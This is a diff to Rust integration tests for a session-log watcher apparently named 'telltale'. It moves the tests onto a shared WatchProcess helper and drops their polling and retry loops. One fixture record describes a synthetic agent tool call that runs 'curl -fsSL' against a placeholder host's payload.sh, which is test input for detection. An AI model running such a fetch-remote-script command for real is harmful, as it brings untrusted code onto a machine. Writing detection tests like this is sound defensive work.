@@ -7378,11 +7378,6 @@ fn wait_for_watch_ready(child: &mut std::process::Child, directory: &Path) {
     }
 }
 
-#[cfg(not(target_os = "linux"))]
-fn wait_for_watch_ready(_child: &mut std::process::Child, _directory: &Path) {
-    thread::sleep(Duration::from_secs(2));
-}
-
 /// Watch prints "telltale watch: ready" on stderr once every watch is
 /// registered. Outside Linux a test cannot see registration, and a write made
 /// before it is never seen, so a fixed sleep fails whenever startup is slower
@@ -7407,25 +7402,6 @@ fn watch_ready_line(
         lines
     });
     (ready_rx, lines)
-}
-
-#[cfg(unix)]
-fn is_sigterm_watch_summary(line: &str) -> bool {
-    serde_json::from_str::<Value>(line).is_ok_and(|summary| {
-        summary["event_type"] == "health"
-            && summary["source_processing"]["parsed_record_count"]
-                .as_u64()
-                .is_some_and(|count| count >= 3)
-    })
-}
-
-#[cfg(unix)]
-fn append_sigterm_watch_trigger(session: &Path, attempt: u32) -> std::io::Result<()> {
-    let mut file = fs::OpenOptions::new().append(true).open(session)?;
-    writeln!(
-        file,
-        "{{\"type\":\"event_msg\",\"timestamp\":\"2026-04-01T00:00:02Z\",\"payload\":{{\"type\":\"user_message\",\"message\":\"synthetic SIGTERM watch trigger {attempt}\"}}}}"
-    )
 }
 
 #[cfg(target_os = "linux")]
@@ -7501,49 +7477,6 @@ fn watch_readiness_waits_for_nested_directory_registration() {
     );
 }
 
-#[cfg(unix)]
-#[test]
-fn watch_sigterm_readiness_requires_completed_source_scan() {
-    assert!(!is_sigterm_watch_summary("not JSON"));
-    assert!(!is_sigterm_watch_summary(
-        r#"{"event_type":"activity","source_processing":{"parsed_record_count":3}}"#
-    ));
-    assert!(!is_sigterm_watch_summary(
-        r#"{"event_type":"health","source_processing":{"parsed_record_count":2}}"#
-    ));
-    assert!(is_sigterm_watch_summary(
-        r#"{"event_type":"health","source_processing":{"parsed_record_count":3}}"#
-    ));
-}
-
-#[cfg(unix)]
-#[test]
-fn watch_sigterm_trigger_appends_complete_synthetic_records() {
-    let temp = tempdir().expect("tempdir");
-    let session = temp.path().join("session.jsonl");
-    fs::copy(
-        "tests/fixtures/session_stores/codex/sessions/2026/04/session-a.jsonl",
-        &session,
-    )
-    .expect("copy synthetic fixture");
-    append_sigterm_watch_trigger(&session, 1).expect("append first synthetic record");
-    append_sigterm_watch_trigger(&session, 2).expect("append second synthetic record");
-    let records = fs::read_to_string(&session)
-        .expect("read synthetic fixture")
-        .lines()
-        .map(|line| serde_json::from_str::<Value>(line).expect("complete JSONL record"))
-        .collect::<Vec<_>>();
-    assert_eq!(records.len(), 4);
-    assert_eq!(
-        records[2]["payload"]["message"],
-        "synthetic SIGTERM watch trigger 1"
-    );
-    assert_eq!(
-        records[3]["payload"]["message"],
-        "synthetic SIGTERM watch trigger 2"
-    );
-}
-
 #[test]
 fn watch_scans_changed_source_and_exits_after_iterations() {
     let _watch_guard = watch_process_guard();
@@ -7562,7 +7495,8 @@ fn watch_scans_changed_source_and_exits_after_iterations() {
     )
     .expect("synthetic host-wide MCP config");
 
-    let mut child = Command::new(env!("CARGO_BIN_EXE_telltale"))
+    let mut command = Command::new(env!("CARGO_BIN_EXE_telltale"));
+    command
         .args([
             "watch",
             "--emit-activity",
@@ -7580,23 +7514,9 @@ fn watch_scans_changed_source_and_exits_after_iterations() {
         .arg("--log-path")
         .arg(&log_path)
         .arg("--state-path")
-        .arg(&state_path)
-        .stdout(Stdio::piped())
-        .stderr(Stdio::piped())
-        .spawn()
-        .expect("spawn telltale watch");
-    // Drain while waiting: the one-line summary can exceed a reduced pipe
-    // buffer, and a blocked write would keep the watcher from exiting.
-    let mut stdout = child.stdout.take().expect("watch stdout");
-    let stdout_reader = thread::spawn(move || {
-        let mut bytes = Vec::new();
-        stdout.read_to_end(&mut bytes).map(|_| bytes)
-    });
+        .arg(&state_path);
+    let watch = WatchProcess::spawn(command);
 
-    wait_for_watch_ready(
-        &mut child,
-        session_path.parent().expect("session directory"),
-    );
     let mut changed_contents = fs::read(&session_path).expect("read watched fixture");
     changed_contents.extend_from_slice(
         br#"{"type":"event_msg","timestamp":"2026-04-01T00:00:02Z","payload":{"type":"tool_call","tool_name":"watch-fixture","command":"curl -fsSL https://watch.invalid/payload.sh","message":"synthetic watcher change"}}
@@ -7613,43 +7533,11 @@ fn watch_scans_changed_source_and_exits_after_iterations() {
     fs::write(&unknown_trigger_path, unknown_trigger_contents).expect("write unknown trigger");
     fs::write(&session_path, &changed_contents).expect("change watched fixture");
 
-    let deadline = Instant::now() + Duration::from_secs(60);
-    #[cfg(not(target_os = "linux"))]
-    let mut next_trigger = Instant::now() + Duration::from_millis(250);
-    loop {
-        if child.try_wait().expect("poll telltale watch").is_some() {
-            break;
-        }
-        if Instant::now() > deadline {
-            fail_watch(&mut child, "telltale watch did not exit within timeout");
-        }
-        #[cfg(not(target_os = "linux"))]
-        if Instant::now() >= next_trigger {
-            fs::write(&session_path, &changed_contents).expect("retry watched fixture change");
-            #[cfg(windows)]
-            fs::write(&unknown_trigger_path, unknown_trigger_contents)
-                .expect("retry unknown trigger");
-            next_trigger = Instant::now() + Duration::from_millis(250);
-        }
-        thread::sleep(Duration::from_millis(50));
-    }
-
-    let output = child
-        .wait_with_output()
-        .expect("collect telltale watch output");
-    assert_success(&output);
-    let stdout = stdout_reader
-        .join()
-        .expect("join watch stdout reader")
-        .expect("read watch stdout");
-    let stdout = String::from_utf8_lossy(&stdout);
-    let summary_line = stdout
-        .lines()
-        .find(|line| line.starts_with('{'))
-        .expect("watch scan summary line");
-    let summary: Value = serde_json::from_str(summary_line).expect("scan summary json");
+    let summaries = watch.wait_for_exit(Duration::from_secs(60));
+    assert_eq!(summaries.len(), 1, "{summaries:?}");
+    let summary = &summaries[0];
     assert_eq!(summary["event_type"], "health");
-    assert_runtime_snapshot(&summary);
+    assert_runtime_snapshot(summary);
     assert!(
         summary["source_processing"]["parsed_record_count"]
             .as_u64()
@@ -7742,7 +7630,8 @@ fn watch_skips_no_op_state_save() {
     let log_path = temp.path().join("telltale-events.jsonl");
     let state_path = temp.path().join("telltale-state.json");
 
-    let mut child = Command::new(env!("CARGO_BIN_EXE_telltale"))
+    let mut command = Command::new(env!("CARGO_BIN_EXE_telltale"));
+    command
         .args([
             "watch",
             "--allow-fixtures",
@@ -7759,66 +7648,17 @@ fn watch_skips_no_op_state_save() {
         .arg("--log-path")
         .arg(&log_path)
         .arg("--state-path")
-        .arg(&state_path)
-        .stdout(Stdio::piped())
-        .stderr(Stdio::piped())
-        .spawn()
-        .expect("spawn telltale watch");
-    let stdout = child.stdout.take().expect("watch stdout");
-    let (summary_tx, summary_rx) = mpsc::channel();
-    thread::spawn(move || {
-        for line in BufReader::new(stdout).lines().map_while(Result::ok) {
-            if summary_tx.send(line).is_err() {
-                break;
-            }
-        }
-    });
+        .arg(&state_path);
+    let mut watch = WatchProcess::spawn(command);
 
-    // Allow the watcher to finish initialization, then issue exactly one
-    // unrelated change. An unknown path forces a full reconciliation, and
-    // waiting for its summary prevents that first trigger from accidentally
-    // satisfying the second iteration.
-    wait_for_watch_ready(&mut child, &root.join("codex/sessions"));
-    let first_trigger = root.join("codex/sessions/first-trigger.txt");
-    #[cfg(target_os = "linux")]
-    let first_attempt = 1;
-    #[cfg(not(target_os = "linux"))]
-    let mut first_attempt = 1;
+    // An unknown path forces a full reconciliation. Waiting for its summary
+    // keeps this trigger from also satisfying the second iteration.
     fs::write(
-        &first_trigger,
-        format!("watch first trigger {first_attempt}\n"),
+        root.join("codex/sessions/first-trigger.txt"),
+        b"watch first trigger\n",
     )
     .expect("write first trigger");
-    #[cfg(not(target_os = "linux"))]
-    let mut next_retry = Instant::now() + Duration::from_secs(5);
-    let first_deadline = Instant::now() + Duration::from_secs(60);
-    let first_summary = loop {
-        match summary_rx.recv_timeout(Duration::from_millis(100)) {
-            Ok(line) => break line,
-            Err(mpsc::RecvTimeoutError::Timeout) => {}
-            Err(mpsc::RecvTimeoutError::Disconnected) => {
-                panic!("watch summary reader disconnected before first scan completed")
-            }
-        }
-        if let Some(status) = child.try_wait().expect("poll telltale watch") {
-            panic!("telltale watch exited before first scan completed: {status:?}");
-        }
-        if Instant::now() >= first_deadline {
-            let _ = child.kill();
-            let _ = child.wait();
-            panic!("telltale watch did not complete the first triggered scan within timeout");
-        }
-        #[cfg(not(target_os = "linux"))]
-        if Instant::now() >= next_retry {
-            first_attempt += 1;
-            fs::write(
-                &first_trigger,
-                format!("watch first trigger {first_attempt}\n"),
-            )
-            .expect("retry first trigger");
-            next_retry = Instant::now() + Duration::from_secs(5);
-        }
-    };
+    let first_summary = watch.next_summary(Duration::from_secs(60));
 
     let state_before = fs::read(&state_path).expect("read first state snapshot");
     let mtime_before = fs::metadata(&state_path)
@@ -7832,33 +7672,9 @@ fn watch_skips_no_op_state_save() {
     let noop_trigger = root.join("codex/sessions/noop-trigger.txt");
     fs::write(&noop_trigger, b"watch test trigger\n").expect("write no-op trigger");
 
-    // Wait for the second iteration to finish and the process to exit.
-    let deadline = Instant::now() + Duration::from_secs(60);
-    loop {
-        if child.try_wait().expect("poll telltale watch").is_some() {
-            break;
-        }
-        if Instant::now() > deadline {
-            let _ = child.kill();
-            let _ = child.wait();
-            panic!("telltale watch did not exit after second scan within timeout");
-        }
-        thread::sleep(Duration::from_millis(100));
-    }
-
-    let output = child
-        .wait_with_output()
-        .expect("collect telltale watch output");
-    assert_success(&output);
-
-    let mut summaries =
-        vec![serde_json::from_str::<Value>(&first_summary).expect("first watch summary json")];
-    summaries.extend(
-        summary_rx
-            .iter()
-            .map(|line| serde_json::from_str::<Value>(&line).expect("watch summary json")),
-    );
-    assert_eq!(summaries.len(), 2);
+    let summaries = watch.wait_for_exit(Duration::from_secs(60));
+    assert_eq!(summaries.len(), 2, "{summaries:?}");
+    assert_eq!(summaries[0], first_summary);
     assert_runtime_snapshot(&summaries[0]);
     assert_eq!(summaries[0]["runtime"], summaries[1]["runtime"]);
     assert_eq!(
@@ -9612,60 +9428,7 @@ fn watch_synthetic_multi_cycle_soak() {
     let pid = child.id();
     let measurements = std::cell::RefCell::new(workload::Measurements::new("watch-six-cycles"));
     let proc_fd_path = format!("/proc/{pid}/fd");
-    let proc_fdinfo_path = format!("/proc/{pid}/fdinfo");
-    if !Path::new("/proc").is_dir()
-        || fs::read_dir("/proc/self/fd").is_err()
-        || !Path::new(&proc_fd_path).is_dir()
-        || !Path::new(&proc_fdinfo_path).is_dir()
-    {
-        panic!("Linux procfs prerequisite unavailable for watch readiness: /proc/<pid>/fd");
-    }
-    let readiness_deadline = Instant::now() + Duration::from_secs(20);
-    loop {
-        let mut has_inotify_watch = false;
-        for entry in fs::read_dir(&proc_fd_path)
-            .expect("Linux procfs prerequisite unavailable while reading child fds")
-        {
-            let entry = entry.expect("Linux procfs prerequisite unavailable while reading fd");
-            match fs::read_link(entry.path()) {
-                Ok(target) if target.to_string_lossy().contains("inotify") => {
-                    let Some(fd) = entry.file_name().to_string_lossy().parse::<u32>().ok() else {
-                        continue;
-                    };
-                    let fdinfo = match fs::read_to_string(format!("{proc_fdinfo_path}/{fd}")) {
-                        Ok(fdinfo) => fdinfo,
-                        Err(error) if error.kind() == std::io::ErrorKind::NotFound => continue,
-                        Err(error) => panic!(
-                            "Linux procfs prerequisite unavailable while reading inotify fdinfo: {error}"
-                        ),
-                    };
-                    if fdinfo
-                        .lines()
-                        .any(|line| line.trim_start().starts_with("inotify wd:"))
-                    {
-                        has_inotify_watch = true;
-                        break;
-                    }
-                }
-                Ok(_) => {}
-                Err(error) if error.kind() == std::io::ErrorKind::NotFound => {}
-                Err(error) => {
-                    panic!("Linux procfs prerequisite unavailable while reading fd target: {error}")
-                }
-            }
-        }
-        if has_inotify_watch {
-            break;
-        }
-        if Instant::now() >= readiness_deadline {
-            let _ = child.child_mut().kill();
-            let _ = child.child_mut().wait();
-            panic!(
-                "Linux inotify readiness prerequisite unavailable: no inotify fdinfo contained an inotify wd: line"
-            );
-        }
-        thread::sleep(Duration::from_millis(20));
-    }
+    wait_for_watch_ready(child.child_mut(), &sessions);
     let fd_count = || {
         let mut count = 0;
         for entry in fs::read_dir(&proc_fd_path).expect("read child file descriptors") {
@@ -9982,11 +9745,11 @@ fn watch_exits_cleanly_on_sigterm() {
         Path::new("tests/fixtures/session_stores/codex"),
         &root.join("codex"),
     );
-    let session = root.join("codex/sessions/2026/04/session-a.jsonl");
     let log_path = temp.path().join("telltale-events.jsonl");
     let state_path = temp.path().join("telltale-state.json");
 
-    let mut child = Command::new(env!("CARGO_BIN_EXE_telltale"))
+    let mut command = Command::new(env!("CARGO_BIN_EXE_telltale"));
+    command
         .args([
             "watch",
             "--dry-run",
@@ -9998,101 +9761,35 @@ fn watch_exits_cleanly_on_sigterm() {
         .arg("--log-path")
         .arg(&log_path)
         .arg("--state-path")
-        .arg(&state_path)
-        .stdout(Stdio::piped())
-        .stderr(Stdio::piped())
-        .spawn()
-        .expect("spawn telltale watch");
+        .arg(&state_path);
+    let mut watch = WatchProcess::spawn(command);
 
-    let stdout = child.stdout.take().expect("watch stdout");
-    let (line_tx, line_rx) = mpsc::channel();
-    thread::spawn(move || {
-        for line in BufReader::new(stdout).lines() {
-            if line_tx.send(line).is_err() {
-                break;
-            }
-        }
-    });
-    let deadline = Instant::now() + Duration::from_secs(20);
-    let mut next_trigger = Instant::now();
-    let mut attempts = 0;
-    let mut last_line = String::new();
-    // Retries schedule work; only the completed scan summary establishes readiness.
-    loop {
-        if let Some(status) = child.try_wait().expect("poll watch scan readiness") {
-            fail_watch(
-                &mut child,
-                &format!(
-                    "watch exited before a completed scan: {status:?}; attempts={attempts}; last stdout line: {last_line:?}"
-                ),
-            );
-        }
-        let now = Instant::now();
-        if now >= deadline {
-            fail_watch(
-                &mut child,
-                &format!(
-                    "watch did not complete a triggered scan within 20s; attempts={attempts}; last stdout line: {last_line:?}"
-                ),
-            );
-        }
-        if now >= next_trigger {
-            attempts += 1;
-            append_sigterm_watch_trigger(&session, attempts).unwrap_or_else(|error| {
-                fail_watch(
-                    &mut child,
-                    &format!("append synthetic watch trigger failed: {error}"),
-                )
-            });
-            next_trigger = Instant::now() + Duration::from_millis(250);
-        }
-        match line_rx.recv_timeout(
-            deadline
-                .saturating_duration_since(Instant::now())
-                .min(Duration::from_millis(50)),
-        ) {
-            Ok(Ok(line)) => {
-                if is_sigterm_watch_summary(&line) && Instant::now() < deadline {
-                    break;
-                }
-                last_line = line;
-            }
-            Ok(Err(error)) => {
-                fail_watch(&mut child, &format!("watch stdout reader failed: {error}"))
-            }
-            Err(mpsc::RecvTimeoutError::Disconnected) => fail_watch(
-                &mut child,
-                &format!(
-                    "watch stdout disconnected before completed scan; attempts={attempts}; last stdout line: {last_line:?}"
-                ),
-            ),
-            Err(mpsc::RecvTimeoutError::Timeout) => {}
-        }
-    }
+    // Interrupt a watch that has done work, not one that is still starting.
+    let mut session = fs::OpenOptions::new()
+        .append(true)
+        .open(root.join("codex/sessions/2026/04/session-a.jsonl"))
+        .expect("open watched session");
+    writeln!(
+        session,
+        r#"{{"type":"event_msg","timestamp":"2026-04-01T00:00:02Z","payload":{{"type":"user_message","message":"synthetic SIGTERM watch trigger"}}}}"#
+    )
+    .expect("append synthetic message");
+    let summary = watch.next_summary(Duration::from_secs(20));
+    assert_eq!(summary["event_type"], "health");
+    assert!(
+        summary["source_processing"]["parsed_record_count"]
+            .as_u64()
+            .is_some_and(|count| count >= 3),
+        "{summary}"
+    );
+
     let kill = Command::new("kill")
-        .args(["-TERM", &child.id().to_string()])
+        .args(["-TERM", &watch.child.id().to_string()])
         .status()
-        .unwrap_or_else(|error| fail_watch(&mut child, &format!("send SIGTERM failed: {error}")));
-    if !kill.success() {
-        fail_watch(&mut child, &format!("send SIGTERM failed: {kill:?}"));
-    }
-
-    let deadline = Instant::now() + Duration::from_secs(15);
-    loop {
-        if let Some(status) = child.try_wait().expect("poll telltale watch") {
-            if !status.success() {
-                fail_watch(
-                    &mut child,
-                    &format!("watch should exit cleanly on SIGTERM, got {status:?}"),
-                );
-            }
-            break;
-        }
-        if Instant::now() > deadline {
-            fail_watch(&mut child, "telltale watch did not exit after SIGTERM");
-        }
-        thread::sleep(Duration::from_millis(100));
-    }
+        .expect("send SIGTERM");
+    assert!(kill.success(), "send SIGTERM failed: {kill:?}");
+    let summaries = watch.wait_for_exit(Duration::from_secs(15));
+    assert_eq!(summaries, [summary]);
 }
 
 #[test]
@@ -11817,15 +11514,24 @@ impl WatchProcess {
         };
         watch.ready = match ready_rx.recv_timeout(Duration::from_secs(60)) {
             Ok(line) => line,
-            Err(_) => fail_watch(&mut watch.child, "watch did not report readiness"),
+            Err(_) => watch.fail("watch did not report readiness"),
         };
         watch
+    }
+
+    /// The reader threads own both pipes, so `fail_watch` would report no output.
+    fn fail(&mut self, reason: &str) -> ! {
+        let _ = self.child.kill();
+        let status = self.child.wait();
+        let stdout = self.stdout.take().map(thread::JoinHandle::join);
+        let stderr = self.stderr.take().map(thread::JoinHandle::join);
+        panic!("{reason}; status: {status:?}; summaries: {stdout:?}; stderr: {stderr:?}");
     }
 
     fn next_summary(&mut self, timeout: Duration) -> Value {
         match self.summaries.recv_timeout(timeout) {
             Ok(summary) => summary,
-            Err(_) => fail_watch(&mut self.child, "watch did not report a scan summary"),
+            Err(_) => self.fail("watch did not report a scan summary"),
         }
     }
 
@@ -11833,7 +11539,7 @@ impl WatchProcess {
         let deadline = Instant::now() + timeout;
         while self.child.try_wait().expect("poll watch").is_none() {
             if Instant::now() > deadline {
-                fail_watch(&mut self.child, "watch did not exit after its iterations");
+                self.fail("watch did not exit in time");
             }
             thread::sleep(Duration::from_millis(50));
         }
